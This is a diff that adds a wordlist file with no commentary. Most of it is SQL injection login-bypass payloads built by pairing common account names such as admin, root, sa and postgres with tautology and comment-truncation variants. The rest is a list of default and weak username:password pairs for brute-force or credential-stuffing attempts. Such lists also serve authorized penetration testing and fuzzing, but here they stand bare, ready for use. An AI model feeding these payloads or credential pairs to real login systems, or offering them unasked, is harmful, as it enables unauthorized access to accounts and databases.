@@ -1,0 +1,1179 @@
+admin' OR '1'='1
+admin" OR "1"="1
+admin' OR 1=1--
+admin" OR 1=1--
+admin' OR '1'='1' --
+admin" OR "1"="1" --
+admin' OR 1=1 #
+admin" OR 1=1 #
+admin' OR 1=1/*
+admin" OR 1=1/*
+admin' OR 'a'='a
+admin" OR "a"="a
+admin' OR 'x'='x'--
+admin" OR "x"="x"--
+admin' OR TRUE--
+admin" OR TRUE--
+admin' OR 1--
+admin" OR 1--
+admin' OR(1=1)--
+admin" OR(1=1)--
+admin' OR '1'='1' LIMIT 1--
+admin" OR "1"="1" LIMIT 1--
+admin'/**/OR/**/1=1--
+admin" /**/OR/**/1=1--
+administrator' OR '1'='1
+administrator" OR "1"="1
+administrator' OR 1=1--
+administrator" OR 1=1--
+administrator' OR '1'='1' --
+administrator" OR "1"="1" --
+administrator' OR 1=1 #
+administrator" OR 1=1 #
+administrator' OR 1=1/*
+administrator" OR 1=1/*
+administrator' OR 'a'='a
+administrator" OR "a"="a
+administrator' OR 'x'='x'--
+administrator" OR "x"="x"--
+administrator' OR TRUE--
+administrator" OR TRUE--
+administrator' OR 1--
+administrator" OR 1--
+administrator' OR(1=1)--
+administrator" OR(1=1)--
+administrator' OR '1'='1' LIMIT 1--
+administrator" OR "1"="1" LIMIT 1--
+administrator'/**/OR/**/1=1--
+administrator" /**/OR/**/1=1--
+root' OR '1'='1
+root" OR "1"="1
+root' OR 1=1--
+root" OR 1=1--
+root' OR '1'='1' --
+root" OR "1"="1" --
+root' OR 1=1 #
+root" OR 1=1 #
+root' OR 1=1/*
+root" OR 1=1/*
+root' OR 'a'='a
+root" OR "a"="a
+root' OR 'x'='x'--
+root" OR "x"="x"--
+root' OR TRUE--
+root" OR TRUE--
+root' OR 1--
+root" OR 1--
+root' OR(1=1)--
+root" OR(1=1)--
+root' OR '1'='1' LIMIT 1--
+root" OR "1"="1" LIMIT 1--
+root'/**/OR/**/1=1--
+root" /**/OR/**/1=1--
+test' OR '1'='1
+test" OR "1"="1
+test' OR 1=1--
+test" OR 1=1--
+test' OR '1'='1' --
+test" OR "1"="1" --
+test' OR 1=1 #
+test" OR 1=1 #
+test' OR 1=1/*
+test" OR 1=1/*
+test' OR 'a'='a
+test" OR "a"="a
+test' OR 'x'='x'--
+test" OR "x"="x"--
+test' OR TRUE--
+test" OR TRUE--
+test' OR 1--
+test" OR 1--
+test' OR(1=1)--
+test" OR(1=1)--
+test' OR '1'='1' LIMIT 1--
+test" OR "1"="1" LIMIT 1--
+test'/**/OR/**/1=1--
+test" /**/OR/**/1=1--
+guest' OR '1'='1
+guest" OR "1"="1
+guest' OR 1=1--
+guest" OR 1=1--
+guest' OR '1'='1' --
+guest" OR "1"="1" --
+guest' OR 1=1 #
+guest" OR 1=1 #
+guest' OR 1=1/*
+guest" OR 1=1/*
+guest' OR 'a'='a
+guest" OR "a"="a
+guest' OR 'x'='x'--
+guest" OR "x"="x"--
+guest' OR TRUE--
+guest" OR TRUE--
+guest' OR 1--
+guest" OR 1--
+guest' OR(1=1)--
+guest" OR(1=1)--
+guest' OR '1'='1' LIMIT 1--
+guest" OR "1"="1" LIMIT 1--
+guest'/**/OR/**/1=1--
+guest" /**/OR/**/1=1--
+user' OR '1'='1
+user" OR "1"="1
+user' OR 1=1--
+user" OR 1=1--
+user' OR '1'='1' --
+user" OR "1"="1" --
+user' OR 1=1 #
+user" OR 1=1 #
+user' OR 1=1/*
+user" OR 1=1/*
+user' OR 'a'='a
+user" OR "a"="a
+user' OR 'x'='x'--
+user" OR "x"="x"--
+user' OR TRUE--
+user" OR TRUE--
+user' OR 1--
+user" OR 1--
+user' OR(1=1)--
+user" OR(1=1)--
+user' OR '1'='1' LIMIT 1--
+user" OR "1"="1" LIMIT 1--
+user'/**/OR/**/1=1--
+user" /**/OR/**/1=1--
+sa' OR '1'='1
+sa" OR "1"="1
+sa' OR 1=1--
+sa" OR 1=1--
+sa' OR '1'='1' --
+sa" OR "1"="1" --
+sa' OR 1=1 #
+sa" OR 1=1 #
+sa' OR 1=1/*
+sa" OR 1=1/*
+sa' OR 'a'='a
+sa" OR "a"="a
+sa' OR 'x'='x'--
+sa" OR "x"="x"--
+sa' OR TRUE--
+sa" OR TRUE--
+sa' OR 1--
+sa" OR 1--
+sa' OR(1=1)--
+sa" OR(1=1)--
+sa' OR '1'='1' LIMIT 1--
+sa" OR "1"="1" LIMIT 1--
+sa'/**/OR/**/1=1--
+sa" /**/OR/**/1=1--
+postgres' OR '1'='1
+postgres" OR "1"="1
+postgres' OR 1=1--
+postgres" OR 1=1--
+postgres' OR '1'='1' --
+postgres" OR "1"="1" --
+postgres' OR 1=1 #
+postgres" OR 1=1 #
+postgres' OR 1=1/*
+postgres" OR 1=1/*
+postgres' OR 'a'='a
+postgres" OR "a"="a
+postgres' OR 'x'='x'--
+postgres" OR "x"="x"--
+postgres' OR TRUE--
+postgres" OR TRUE--
+postgres' OR 1--
+postgres" OR 1--
+postgres' OR(1=1)--
+postgres" OR(1=1)--
+postgres' OR '1'='1' LIMIT 1--
+postgres" OR "1"="1" LIMIT 1--
+postgres'/**/OR/**/1=1--
+postgres" /**/OR/**/1=1--
+mysql' OR '1'='1
+mysql" OR "1"="1
+mysql' OR 1=1--
+mysql" OR 1=1--
+mysql' OR '1'='1' --
+mysql" OR "1"="1" --
+mysql' OR 1=1 #
+mysql" OR 1=1 #
+mysql' OR 1=1/*
+mysql" OR 1=1/*
+mysql' OR 'a'='a
+mysql" OR "a"="a
+mysql' OR 'x'='x'--
+mysql" OR "x"="x"--
+mysql' OR TRUE--
+mysql" OR TRUE--
+mysql' OR 1--
+mysql" OR 1--
+mysql' OR(1=1)--
+mysql" OR(1=1)--
+mysql' OR '1'='1' LIMIT 1--
+mysql" OR "1"="1" LIMIT 1--
+mysql'/**/OR/**/1=1--
+mysql" /**/OR/**/1=1--
+oracle' OR '1'='1
+oracle" OR "1"="1
+oracle' OR 1=1--
+oracle" OR 1=1--
+oracle' OR '1'='1' --
+oracle" OR "1"="1" --
+oracle' OR 1=1 #
+oracle" OR 1=1 #
+oracle' OR 1=1/*
+oracle" OR 1=1/*
+oracle' OR 'a'='a
+oracle" OR "a"="a
+oracle' OR 'x'='x'--
+oracle" OR "x"="x"--
+oracle' OR TRUE--
+oracle" OR TRUE--
+oracle' OR 1--
+oracle" OR 1--
+oracle' OR(1=1)--
+oracle" OR(1=1)--
+oracle' OR '1'='1' LIMIT 1--
+oracle" OR "1"="1" LIMIT 1--
+oracle'/**/OR/**/1=1--
+oracle" /**/OR/**/1=1--
+sys' OR '1'='1
+sys" OR "1"="1
+sys' OR 1=1--
+sys" OR 1=1--
+sys' OR '1'='1' --
+sys" OR "1"="1" --
+sys' OR 1=1 #
+sys" OR 1=1 #
+sys' OR 1=1/*
+sys" OR 1=1/*
+sys' OR 'a'='a
+sys" OR "a"="a
+sys' OR 'x'='x'--
+sys" OR "x"="x"--
+sys' OR TRUE--
+sys" OR TRUE--
+sys' OR 1--
+sys" OR 1--
+sys' OR(1=1)--
+sys" OR(1=1)--
+sys' OR '1'='1' LIMIT 1--
+sys" OR "1"="1" LIMIT 1--
+sys'/**/OR/**/1=1--
+sys" /**/OR/**/1=1--
+webmaster' OR '1'='1
+webmaster" OR "1"="1
+webmaster' OR 1=1--
+webmaster" OR 1=1--
+webmaster' OR '1'='1' --
+webmaster" OR "1"="1" --
+webmaster' OR 1=1 #
+webmaster" OR 1=1 #
+webmaster' OR 1=1/*
+webmaster" OR 1=1/*
+webmaster' OR 'a'='a
+webmaster" OR "a"="a
+webmaster' OR 'x'='x'--
+webmaster" OR "x"="x"--
+webmaster' OR TRUE--
+webmaster" OR TRUE--
+webmaster' OR 1--
+webmaster" OR 1--
+webmaster' OR(1=1)--
+webmaster" OR(1=1)--
+webmaster' OR '1'='1' LIMIT 1--
+webmaster" OR "1"="1" LIMIT 1--
+webmaster'/**/OR/**/1=1--
+webmaster" /**/OR/**/1=1--
+support' OR '1'='1
+support" OR "1"="1
+support' OR 1=1--
+support" OR 1=1--
+support' OR '1'='1' --
+support" OR "1"="1" --
+support' OR 1=1 #
+support" OR 1=1 #
+support' OR 1=1/*
+support" OR 1=1/*
+support' OR 'a'='a
+support" OR "a"="a
+support' OR 'x'='x'--
+support" OR "x"="x"--
+support' OR TRUE--
+support" OR TRUE--
+support' OR 1--
+support" OR 1--
+support' OR(1=1)--
+support" OR(1=1)--
+support' OR '1'='1' LIMIT 1--
+support" OR "1"="1" LIMIT 1--
+support'/**/OR/**/1=1--
+support" /**/OR/**/1=1--
+info' OR '1'='1
+info" OR "1"="1
+info' OR 1=1--
+info" OR 1=1--
+info' OR '1'='1' --
+info" OR "1"="1" --
+info' OR 1=1 #
+info" OR 1=1 #
+info' OR 1=1/*
+info" OR 1=1/*
+info' OR 'a'='a
+info" OR "a"="a
+info' OR 'x'='x'--
+info" OR "x"="x"--
+info' OR TRUE--
+info" OR TRUE--
+info' OR 1--
+info" OR 1--
+info' OR(1=1)--
+info" OR(1=1)--
+info' OR '1'='1' LIMIT 1--
+info" OR "1"="1" LIMIT 1--
+info'/**/OR/**/1=1--
+info" /**/OR/**/1=1--
+demo' OR '1'='1
+demo" OR "1"="1
+demo' OR 1=1--
+demo" OR 1=1--
+demo' OR '1'='1' --
+demo" OR "1"="1" --
+demo' OR 1=1 #
+demo" OR 1=1 #
+demo' OR 1=1/*
+demo" OR 1=1/*
+demo' OR 'a'='a
+demo" OR "a"="a
+demo' OR 'x'='x'--
+demo" OR "x"="x"--
+demo' OR TRUE--
+demo" OR TRUE--
+demo' OR 1--
+demo" OR 1--
+demo' OR(1=1)--
+demo" OR(1=1)--
+demo' OR '1'='1' LIMIT 1--
+demo" OR "1"="1" LIMIT 1--
+demo'/**/OR/**/1=1--
+demo" /**/OR/**/1=1--
+operator' OR '1'='1
+operator" OR "1"="1
+operator' OR 1=1--
+operator" OR 1=1--
+operator' OR '1'='1' --
+operator" OR "1"="1" --
+operator' OR 1=1 #
+operator" OR 1=1 #
+operator' OR 1=1/*
+operator" OR 1=1/*
+operator' OR 'a'='a
+operator" OR "a"="a
+operator' OR 'x'='x'--
+operator" OR "x"="x"--
+operator' OR TRUE--
+operator" OR TRUE--
+operator' OR 1--
+operator" OR 1--
+operator' OR(1=1)--
+operator" OR(1=1)--
+operator' OR '1'='1' LIMIT 1--
+operator" OR "1"="1" LIMIT 1--
+operator'/**/OR/**/1=1--
+operator" /**/OR/**/1=1--
+manager' OR '1'='1
+manager" OR "1"="1
+manager' OR 1=1--
+manager" OR 1=1--
+manager' OR '1'='1' --
+manager" OR "1"="1" --
+manager' OR 1=1 #
+manager" OR 1=1 #
+manager' OR 1=1/*
+manager" OR 1=1/*
+manager' OR 'a'='a
+manager" OR "a"="a
+manager' OR 'x'='x'--
+manager" OR "x"="x"--
+manager' OR TRUE--
+manager" OR TRUE--
+manager' OR 1--
+manager" OR 1--
+manager' OR(1=1)--
+manager" OR(1=1)--
+manager' OR '1'='1' LIMIT 1--
+manager" OR "1"="1" LIMIT 1--
+manager'/**/OR/**/1=1--
+manager" /**/OR/**/1=1--
+superuser' OR '1'='1
+superuser" OR "1"="1
+superuser' OR 1=1--
+superuser" OR 1=1--
+superuser' OR '1'='1' --
+superuser" OR "1"="1" --
+superuser' OR 1=1 #
+superuser" OR 1=1 #
+superuser' OR 1=1/*
+superuser" OR 1=1/*
+superuser' OR 'a'='a
+superuser" OR "a"="a
+superuser' OR 'x'='x'--
+superuser" OR "x"="x"--
+superuser' OR TRUE--
+superuser" OR TRUE--
+superuser' OR 1--
+superuser" OR 1--
+superuser' OR(1=1)--
+superuser" OR(1=1)--
+superuser' OR '1'='1' LIMIT 1--
+superuser" OR "1"="1" LIMIT 1--
+superuser'/**/OR/**/1=1--
+superuser" /**/OR/**/1=1--
+dbadmin' OR '1'='1
+dbadmin" OR "1"="1
+dbadmin' OR 1=1--
+dbadmin" OR 1=1--
+dbadmin' OR '1'='1' --
+dbadmin" OR "1"="1" --
+dbadmin' OR 1=1 #
+dbadmin" OR 1=1 #
+dbadmin' OR 1=1/*
+dbadmin" OR 1=1/*
+dbadmin' OR 'a'='a
+dbadmin" OR "a"="a
+dbadmin' OR 'x'='x'--
+dbadmin" OR "x"="x"--
+dbadmin' OR TRUE--
+dbadmin" OR TRUE--
+dbadmin' OR 1--
+dbadmin" OR 1--
+dbadmin' OR(1=1)--
+dbadmin" OR(1=1)--
+dbadmin' OR '1'='1' LIMIT 1--
+dbadmin" OR "1"="1" LIMIT 1--
+dbadmin'/**/OR/**/1=1--
+dbadmin" /**/OR/**/1=1--
+app' OR '1'='1
+app" OR "1"="1
+app' OR 1=1--
+app" OR 1=1--
+app' OR '1'='1' --
+app" OR "1"="1" --
+app' OR 1=1 #
+app" OR 1=1 #
+app' OR 1=1/*
+app" OR 1=1/*
+app' OR 'a'='a
+app" OR "a"="a
+app' OR 'x'='x'--
+app" OR "x"="x"--
+app' OR TRUE--
+app" OR TRUE--
+app' OR 1--
+app" OR 1--
+app' OR(1=1)--
+app" OR(1=1)--
+app' OR '1'='1' LIMIT 1--
+app" OR "1"="1" LIMIT 1--
+app'/**/OR/**/1=1--
+app" /**/OR/**/1=1--
+api' OR '1'='1
+api" OR "1"="1
+api' OR 1=1--
+api" OR 1=1--
+api' OR '1'='1' --
+api" OR "1"="1" --
+api' OR 1=1 #
+api" OR 1=1 #
+api' OR 1=1/*
+api" OR 1=1/*
+api' OR 'a'='a
+api" OR "a"="a
+api' OR 'x'='x'--
+api" OR "x"="x"--
+api' OR TRUE--
+api" OR TRUE--
+api' OR 1--
+api" OR 1--
+api' OR(1=1)--
+api" OR(1=1)--
+api' OR '1'='1' LIMIT 1--
+api" OR "1"="1" LIMIT 1--
+api'/**/OR/**/1=1--
+api" /**/OR/**/1=1--
+dev' OR '1'='1
+dev" OR "1"="1
+dev' OR 1=1--
+dev" OR 1=1--
+dev' OR '1'='1' --
+dev" OR "1"="1" --
+dev' OR 1=1 #
+dev" OR 1=1 #
+dev' OR 1=1/*
+dev" OR 1=1/*
+dev' OR 'a'='a
+dev" OR "a"="a
+dev' OR 'x'='x'--
+dev" OR "x"="x"--
+dev' OR TRUE--
+dev" OR TRUE--
+dev' OR 1--
+dev" OR 1--
+dev' OR(1=1)--
+dev" OR(1=1)--
+dev' OR '1'='1' LIMIT 1--
+dev" OR "1"="1" LIMIT 1--
+dev'/**/OR/**/1=1--
+dev" /**/OR/**/1=1--
+ftp' OR '1'='1
+ftp" OR "1"="1
+ftp' OR 1=1--
+ftp" OR 1=1--
+ftp' OR '1'='1' --
+ftp" OR "1"="1" --
+ftp' OR 1=1 #
+ftp" OR 1=1 #
+ftp' OR 1=1/*
+ftp" OR 1=1/*
+ftp' OR 'a'='a
+ftp" OR "a"="a
+ftp' OR 'x'='x'--
+ftp" OR "x"="x"--
+ftp' OR TRUE--
+ftp" OR TRUE--
+ftp' OR 1--
+ftp" OR 1--
+ftp' OR(1=1)--
+ftp" OR(1=1)--
+ftp' OR '1'='1' LIMIT 1--
+ftp" OR "1"="1" LIMIT 1--
+ftp'/**/OR/**/1=1--
+ftp" /**/OR/**/1=1--
+www' OR '1'='1
+www" OR "1"="1
+www' OR 1=1--
+www" OR 1=1--
+www' OR '1'='1' --
+www" OR "1"="1" --
+www' OR 1=1 #
+www" OR 1=1 #
+www' OR 1=1/*
+www" OR 1=1/*
+www' OR 'a'='a
+www" OR "a"="a
+www' OR 'x'='x'--
+www" OR "x"="x"--
+www' OR TRUE--
+www" OR TRUE--
+www' OR 1--
+www" OR 1--
+www' OR(1=1)--
+www" OR(1=1)--
+www' OR '1'='1' LIMIT 1--
+www" OR "1"="1" LIMIT 1--
+www'/**/OR/**/1=1--
+www" /**/OR/**/1=1--
+backup' OR '1'='1
+backup" OR "1"="1
+backup' OR 1=1--
+backup" OR 1=1--
+backup' OR '1'='1' --
+backup" OR "1"="1" --
+backup' OR 1=1 #
+backup" OR 1=1 #
+backup' OR 1=1/*
+backup" OR 1=1/*
+backup' OR 'a'='a
+backup" OR "a"="a
+backup' OR 'x'='x'--
+backup" OR "x"="x"--
+backup' OR TRUE--
+backup" OR TRUE--
+backup' OR 1--
+backup" OR 1--
+backup' OR(1=1)--
+backup" OR(1=1)--
+backup' OR '1'='1' LIMIT 1--
+backup" OR "1"="1" LIMIT 1--
+backup'/**/OR/**/1=1--
+backup" /**/OR/**/1=1--
+nobody' OR '1'='1
+nobody" OR "1"="1
+nobody' OR 1=1--
+nobody" OR 1=1--
+nobody' OR '1'='1' --
+nobody" OR "1"="1" --
+nobody' OR 1=1 #
+nobody" OR 1=1 #
+nobody' OR 1=1/*
+nobody" OR 1=1/*
+nobody' OR 'a'='a
+nobody" OR "a"="a
+nobody' OR 'x'='x'--
+nobody" OR "x"="x"--
+nobody' OR TRUE--
+nobody" OR TRUE--
+nobody' OR 1--
+nobody" OR 1--
+nobody' OR(1=1)--
+nobody" OR(1=1)--
+nobody' OR '1'='1' LIMIT 1--
+nobody" OR "1"="1" LIMIT 1--
+nobody'/**/OR/**/1=1--
+nobody" /**/OR/**/1=1--
+service' OR '1'='1
+service" OR "1"="1
+service' OR 1=1--
+service" OR 1=1--
+service' OR '1'='1' --
+service" OR "1"="1" --
+service' OR 1=1 #
+service" OR 1=1 #
+service' OR 1=1/*
+service" OR 1=1/*
+service' OR 'a'='a
+service" OR "a"="a
+service' OR 'x'='x'--
+service" OR "x"="x"--
+service' OR TRUE--
+service" OR TRUE--
+service' OR 1--
+service" OR 1--
+service' OR(1=1)--
+service" OR(1=1)--
+service' OR '1'='1' LIMIT 1--
+service" OR "1"="1" LIMIT 1--
+service'/**/OR/**/1=1--
+service" /**/OR/**/1=1--
+system' OR '1'='1
+system" OR "1"="1
+system' OR 1=1--
+system" OR 1=1--
+system' OR '1'='1' --
+system" OR "1"="1" --
+system' OR 1=1 #
+system" OR 1=1 #
+system' OR 1=1/*
+system" OR 1=1/*
+system' OR 'a'='a
+system" OR "a"="a
+system' OR 'x'='x'--
+system" OR "x"="x"--
+system' OR TRUE--
+system" OR TRUE--
+system' OR 1--
+system" OR 1--
+system' OR(1=1)--
+system" OR(1=1)--
+system' OR '1'='1' LIMIT 1--
+system" OR "1"="1" LIMIT 1--
+system'/**/OR/**/1=1--
+system" /**/OR/**/1=1--
+master' OR '1'='1
+master" OR "1"="1
+master' OR 1=1--
+master" OR 1=1--
+master' OR '1'='1' --
+master" OR "1"="1" --
+master' OR 1=1 #
+master" OR 1=1 #
+master' OR 1=1/*
+master" OR 1=1/*
+master' OR 'a'='a
+master" OR "a"="a
+master' OR 'x'='x'--
+master" OR "x"="x"--
+master' OR TRUE--
+master" OR TRUE--
+master' OR 1--
+master" OR 1--
+master' OR(1=1)--
+master" OR(1=1)--
+master' OR '1'='1' LIMIT 1--
+master" OR "1"="1" LIMIT 1--
+master'/**/OR/**/1=1--
+master" /**/OR/**/1=1--
+public' OR '1'='1
+public" OR "1"="1
+public' OR 1=1--
+public" OR 1=1--
+public' OR '1'='1' --
+public" OR "1"="1" --
+public' OR 1=1 #
+public" OR 1=1 #
+public' OR 1=1/*
+public" OR 1=1/*
+public' OR 'a'='a
+public" OR "a"="a
+public' OR 'x'='x'--
+public" OR "x"="x"--
+public' OR TRUE--
+public" OR TRUE--
+public' OR 1--
+public" OR 1--
+public' OR(1=1)--
+public" OR(1=1)--
+public' OR '1'='1' LIMIT 1--
+public" OR "1"="1" LIMIT 1--
+public'/**/OR/**/1=1--
+public" /**/OR/**/1=1--
+anonymous' OR '1'='1
+anonymous" OR "1"="1
+anonymous' OR 1=1--
+anonymous" OR 1=1--
+anonymous' OR '1'='1' --
+anonymous" OR "1"="1" --
+anonymous' OR 1=1 #
+anonymous" OR 1=1 #
+anonymous' OR 1=1/*
+anonymous" OR 1=1/*
+anonymous' OR 'a'='a
+anonymous" OR "a"="a
+anonymous' OR 'x'='x'--
+anonymous" OR "x"="x"--
+anonymous' OR TRUE--
+anonymous" OR TRUE--
+anonymous' OR 1--
+anonymous" OR 1--
+anonymous' OR(1=1)--
+anonymous" OR(1=1)--
+anonymous' OR '1'='1' LIMIT 1--
+anonymous" OR "1"="1" LIMIT 1--
+anonymous'/**/OR/**/1=1--
+anonymous" /**/OR/**/1=1--
+admin:password
+admin:123456
+admin:admin123
+admin:letmein
+admin:qwerty
+admin:welcome
+admin:test123
+admin:root
+admin:toor
+admin:pass
+admin:secret
+admin:changeme
+admin:1234
+admin:12345678
+admin:abc123
+admin:iloveyou
+admin:monkey
+admin:dragon
+admin:sunshine
+admin:princess
+admin:football
+admin:baseball
+admin:trustno1
+admin:master
+admin:shadow
+admin:superman
+admin:batman
+admin:starwars
+admin:pass1234
+administrator:password
+administrator:123456
+administrator:admin123
+administrator:letmein
+administrator:qwerty
+administrator:welcome
+administrator:test123
+administrator:root
+administrator:toor
+administrator:pass
+administrator:secret
+administrator:changeme
+administrator:1234
+administrator:12345678
+administrator:abc123
+administrator:iloveyou
+administrator:monkey
+administrator:dragon
+administrator:sunshine
+administrator:princess
+administrator:football
+administrator:baseball
+administrator:trustno1
+administrator:master
+administrator:shadow
+administrator:superman
+administrator:batman
+administrator:starwars
+administrator:pass1234
+root:password
+root:123456
+root:admin123
+root:letmein
+root:qwerty
+root:welcome
+root:test123
+root:root
+root:toor
+root:pass
+root:secret
+root:changeme
+root:1234
+root:12345678
+root:abc123
+root:iloveyou
+root:monkey
+root:dragon
+root:sunshine
+root:princess
+root:football
+root:baseball
+root:trustno1
+root:master
+root:shadow
+root:superman
+root:batman
+root:starwars
+root:pass1234
+test:password
+test:123456
+test:admin123
+test:letmein
+test:qwerty
+test:welcome
+test:test123
+test:root
+test:toor
+test:pass
+test:secret
+test:changeme
+test:1234
+test:12345678
+test:abc123
+test:iloveyou
+test:monkey
+test:dragon
+test:sunshine
+test:princess
+test:football
+test:baseball
+test:trustno1
+test:master
+test:shadow
+test:superman
+test:batman
+test:starwars
+test:pass1234
+guest:password
+guest:123456
+guest:admin123
+guest:letmein
+guest:qwerty
+guest:welcome
+guest:test123
+guest:root
+guest:toor
+guest:pass
+guest:secret
+guest:changeme
+guest:1234
+guest:12345678
+guest:abc123
+guest:iloveyou
+guest:monkey
+guest:dragon
+guest:sunshine
+guest:princess
+guest:football
+guest:baseball
+guest:trustno1
+guest:master
+guest:shadow
+guest:superman
+guest:batman
+guest:starwars
+guest:pass1234
+user:password
+user:123456
+user:admin123
+user:letmein
+user:qwerty
+user:welcome
+user:test123
+user:root
+user:toor
+user:pass
+user:secret
+user:changeme
+user:1234
+user:12345678
+user:abc123
+user:iloveyou
+user:monkey
+user:dragon
+user:sunshine
+user:princess
+user:football
+user:baseball
+user:trustno1
+user:master
+user:shadow
+user:superman
+user:batman
+user:starwars
+user:pass1234
+sa:password
+sa:123456
+sa:admin123
+sa:letmein
+sa:qwerty
+sa:welcome
+sa:test123
+sa:root
+sa:toor
+sa:pass
+sa:secret
+sa:changeme
+sa:1234
+sa:12345678
+sa:abc123
+sa:iloveyou
+sa:monkey
+sa:dragon
+sa:sunshine
+sa:princess
+sa:football
+sa:baseball
+sa:trustno1
+sa:master
+sa:shadow
+sa:superman
+sa:batman
+sa:starwars
+sa:pass1234
+postgres:password
+postgres:123456
+postgres:admin123
+postgres:letmein
+postgres:qwerty
+postgres:welcome
+postgres:test123
+postgres:root
+postgres:toor
+postgres:pass
+postgres:secret
+postgres:changeme
+postgres:1234
+postgres:12345678
+postgres:abc123
+postgres:iloveyou
+postgres:monkey
+postgres:dragon
+postgres:sunshine
+postgres:princess
+postgres:football
+postgres:baseball
+postgres:trustno1
+postgres:master
+postgres:shadow
+postgres:superman
+postgres:batman
+postgres:starwars
+postgres:pass1234
+mysql:password
+mysql:123456
+mysql:admin123
+mysql:letmein
+mysql:qwerty
+mysql:welcome
+mysql:test123
+mysql:root
+mysql:toor
+mysql:pass
+mysql:secret
+mysql:changeme
+mysql:1234
+mysql:12345678
+mysql:abc123
+mysql:iloveyou
+mysql:monkey
+mysql:dragon
+mysql:sunshine
+mysql:princess
+mysql:football
+mysql:baseball
+mysql:trustno1
+mysql:master
+mysql:shadow
+mysql:superman
+mysql:batman
+mysql:starwars
+mysql:pass1234
+oracle:password
+oracle:123456
+oracle:admin123
+oracle:letmein
+oracle:qwerty
+oracle:welcome
+oracle:test123
+oracle:root
+oracle:toor
+oracle:pass
+oracle:secret
+oracle:changeme
+oracle:1234
+oracle:12345678
+oracle:abc123
+oracle:iloveyou
+oracle:monkey
+oracle:dragon
+oracle:sunshine
+oracle:princess
+oracle:football
+oracle:baseball
+oracle:trustno1
+oracle:master
+oracle:shadow
+oracle:superman
+oracle:batman
+oracle:starwars
+oracle:pass1234
+sys:password
+sys:123456
+sys:admin123
+sys:letmein
+sys:qwerty
+sys:welcome
+sys:test123
+sys:root
+sys:toor
+sys:pass
+sys:secret
+sys:changeme
+sys:1234
+sys:12345678
+sys:abc123
+sys:iloveyou
+sys:monkey
+sys:dragon
+sys:sunshine
+sys:princess
+sys:football
+sys:baseball
+sys:trustno1
+sys:master
+sys:shadow
+sys:superman
+sys:batman
+sys:starwars
+sys:pass1234
+webmaster:password
+webmaster:123456
+webmaster:admin123
+webmaster:letmein
+webmaster:qwerty
+webmaster:welcome
+webmaster:test123
+webmaster:root
+webmaster:toor
+webmaster:pass
+webmaster:secret
+webmaster:changeme
+webmaster:1234
+webmaster:12345678
+webmaster:abc123
+webmaster:iloveyou
+webmaster:monkey
+webmaster:dragon
+webmaster:sunshine
+webmaster:princess
+webmaster:football
+webmaster:baseball
+webmaster:trustno1
+webmaster:master
+webmaster:shadow
+webmaster:superman
+webmaster:batman
+webmaster:starwars
+webmaster:pass1234
+support:password
+support:123456
+support:admin123
+support:letmein
+support:qwerty
+support:welcome
+support:test123
+support:root
+support:toor
+support:pass
+support:secret
+support:changeme
+support:1234
+support:12345678
+support:abc123
+support:iloveyou
+support:monkey
+support:dragon
+support:sunshine
+support:princess
+support:football
+support:baseball
+support:trustno1
+support:master
+support:shadow
+support:superman
+support:batman
+support:starwars
+support:pass1234
+info:password
+info:123456
+info:admin123
+info:letmein
+info:qwerty
+info:welcome
+info:test123
+info:root
+info:toor
+info:pass
+info:secret
+info:changeme
+info:1234
+info:12345678
+info:abc123
+info:iloveyou
+info:monkey
+info:dragon
+info:sunshine
+info:princess
+info:football
+info:baseball
+info:trustno1
+info:master
+info:shadow
+info:superman
+info:batman
+info:starwars
+info:pass1234
+demo:password
+demo:123456
+demo:admin123
+demo:letmein
+demo:qwerty
+demo:welcome
+demo:test123
+demo:root
+demo:toor
+demo:pass
+demo:secret
+demo:changeme
+demo:1234
+demo:12345678
+demo:abc123
+demo:iloveyou
+demo:monkey
+demo:dragon
+demo:sunshine
+demo:princess
+demo:football
+demo:baseball
+demo:trustno1
+demo:master
+demo:shadow
+demo:superman
+demo:batman
+demo:starwars
+demo:pass1234
